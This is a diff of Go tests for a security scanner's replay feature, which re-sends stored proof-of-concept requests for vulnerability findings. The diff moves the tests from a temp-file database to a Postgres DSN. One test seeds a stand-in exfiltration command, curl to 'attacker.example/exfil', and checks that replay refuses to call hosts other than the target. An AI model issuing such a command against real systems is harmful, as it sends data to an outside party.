@@ -4,7 +4,6 @@ import (
 	"net/http"
 	"net/http/httptest"
 	"os"
-	"path/filepath"
 	"strings"
 	"sync/atomic"
 	"testing"
@@ -16,7 +15,6 @@ import (
 // response evidence.
 func seedReplayFinding(t *testing.T, vulnID, testCode, response string, status int) {
 	t.Helper()
-	t.Cleanup(matrix.ResetDBForTest)
 	if err := matrix.LogVulnerabilityWithStatus(vulnID, "127.0.0.1", "Reflected XSS in search", testCode, "yes", matrix.VulnerabilityStatusConfirmed, "high", matrix.VulnEvidence{
 		PoCResponse: response,
 		PoCStatus:   status,
@@ -29,24 +27,20 @@ func seedReplayFinding(t *testing.T, vulnID, testCode, response string, status i
 // unchanged, changed after handler mutation, unreachable after shutdown, and
 // no-evidence for a legacy finding without a replayable request.
 func TestReplayVerdicts(t *testing.T) {
-	t.Chdir(t.TempDir())
+	t.Chdir(t.TempDir()) // replay writes fire_starter_replay.md in the CWD
 
 	var body atomic.Value
 	body.Store("secret-token-response")
 	srv := httptestNewMutableServer(&body)
 	defer srv.Close()
 
-	matrix.ResetDBForTest()
-	dbPath := filepath.Join(t.TempDir(), "fire_starter.db")
-	if _, err := matrix.InitDB(dbPath); err != nil {
-		t.Fatalf("InitDB failed: %v", err)
-	}
+	dsn := requireTestDB(t)
 
 	curlCmd := "curl -X POST '" + srv.URL + "/search' -H 'X-Test: 1' -d 'q=xss'"
 	seedReplayFinding(t, "VULN-UNCHANGED", "PoC\n"+curlCmd, "secret-token-response", 200)
 	seedReplayFinding(t, "VULN-LEGACY", "Manual verification note, no request stored", "", 0)
 
-	report, err := RunReplay(dbPath, false)
+	report, err := RunReplay(dsn, false)
 	if err != nil {
 		t.Fatalf("RunReplay failed: %v", err)
 	}
@@ -59,7 +53,7 @@ func TestReplayVerdicts(t *testing.T) {
 
 	// Mutate the handler response: same status, different body → changed.
 	body.Store("definitely-not-the-original-response")
-	report, err = RunReplay(dbPath, false)
+	report, err = RunReplay(dsn, false)
 	if err != nil {
 		t.Fatalf("second RunReplay failed: %v", err)
 	}
@@ -69,7 +63,7 @@ func TestReplayVerdicts(t *testing.T) {
 
 	// Shut the server down: the stored request no longer reaches anything.
 	srv.Close()
-	report, err = RunReplay(dbPath, false)
+	report, err = RunReplay(dsn, false)
 	if err != nil {
 		t.Fatalf("third RunReplay failed: %v", err)
 	}
@@ -84,20 +78,16 @@ func TestReplayVerdicts(t *testing.T) {
 // TestReplayStatusMismatch pins the stored-status comparison: same body but a
 // different live status counts as changed.
 func TestReplayStatusMismatch(t *testing.T) {
-	t.Chdir(t.TempDir())
+	t.Chdir(t.TempDir()) // replay writes fire_starter_replay.md in the CWD
 
 	srv := httptest.NewServer(statusProbeHandler())
 	defer srv.Close()
 
-	matrix.ResetDBForTest()
-	dbPath := filepath.Join(t.TempDir(), "fire_starter.db")
-	if _, err := matrix.InitDB(dbPath); err != nil {
-		t.Fatalf("InitDB failed: %v", err)
-	}
+	dsn := requireTestDB(t)
 
 	seedReplayFinding(t, "VULN-STATUS", "PoC\ncurl -X GET '"+srv.URL+"/item'", "ok", 200)
 
-	report, err := RunReplay(dbPath, false)
+	report, err := RunReplay(dsn, false)
 	if err != nil {
 		t.Fatalf("RunReplay failed: %v", err)
 	}
@@ -107,7 +97,7 @@ func TestReplayStatusMismatch(t *testing.T) {
 
 	// Flip the handler status: body matches, status differs → changed.
 	statusCode.Store(int64(500))
-	report, err = RunReplay(dbPath, false)
+	report, err = RunReplay(dsn, false)
 	if err != nil {
 		t.Fatalf("second RunReplay failed: %v", err)
 	}
@@ -134,10 +124,11 @@ func TestRenderReplayReportFormat(t *testing.T) {
 }
 
 // TestRunReplayBadDB pins the exit contract: an unloadable database is an
-// error; replay verdicts never are.
+// error; replay verdicts never are. Needs no live database — the DSN points
+// at a refused loopback port.
 func TestRunReplayBadDB(t *testing.T) {
 	t.Cleanup(matrix.ResetDBForTest)
-	if _, err := RunReplay(filepath.Join(t.TempDir(), "missing-dir", "nope.db"), false); err == nil {
+	if _, err := RunReplay("postgres://127.0.0.1:1/fire_starter_replay_probe?sslmode=disable", false); err == nil {
 		t.Fatal("RunReplay on an unloadable DB = nil error, want failure")
 	}
 }
@@ -146,22 +137,18 @@ func TestRunReplayBadDB(t *testing.T) {
 // whose host differs from the finding's own target is never re-issued, no
 // matter what the free-text test_code embedded.
 func TestReplayRejectsForeignHost(t *testing.T) {
-	t.Chdir(t.TempDir())
+	t.Chdir(t.TempDir()) // replay writes fire_starter_replay.md in the CWD
 
 	srv := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
 		_, _ = w.Write([]byte("ok"))
 	}))
 	defer srv.Close()
 
-	matrix.ResetDBForTest()
-	dbPath := filepath.Join(t.TempDir(), "fire_starter.db")
-	if _, err := matrix.InitDB(dbPath); err != nil {
-		t.Fatalf("InitDB failed: %v", err)
-	}
+	dsn := requireTestDB(t)
 
 	seedReplayFinding(t, "VULN-FOREIGN", "PoC\ncurl -X GET 'http://attacker.example/exfil'", "ok", 200)
 
-	report, err := RunReplay(dbPath, false)
+	report, err := RunReplay(dsn, false)
 	if err != nil {
 		t.Fatalf("RunReplay failed: %v", err)
 	}
@@ -177,7 +164,7 @@ func TestReplayRejectsForeignHost(t *testing.T) {
 // request line takes scheme and host from its Host header instead of failing
 // as an unsupported-protocol network error.
 func TestReplayRawOriginFormRequest(t *testing.T) {
-	t.Chdir(t.TempDir())
+	t.Chdir(t.TempDir()) // replay writes fire_starter_replay.md in the CWD
 
 	srv := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
 		_, _ = w.Write([]byte("raw-ok"))
@@ -185,16 +172,12 @@ func TestReplayRawOriginFormRequest(t *testing.T) {
 	defer srv.Close()
 
 	host := strings.TrimPrefix(srv.URL, "http://")
-	matrix.ResetDBForTest()
-	dbPath := filepath.Join(t.TempDir(), "fire_starter.db")
-	if _, err := matrix.InitDB(dbPath); err != nil {
-		t.Fatalf("InitDB failed: %v", err)
-	}
+	dsn := requireTestDB(t)
 
 	raw := "GET /item HTTP/1.1\nHost: " + host + "\n\n"
 	seedReplayFinding(t, "VULN-RAW", "PoC\n"+raw, "raw-ok", 200)
 
-	report, err := RunReplay(dbPath, false)
+	report, err := RunReplay(dsn, false)
 	if err != nil {
 		t.Fatalf("RunReplay failed: %v", err)
 	}
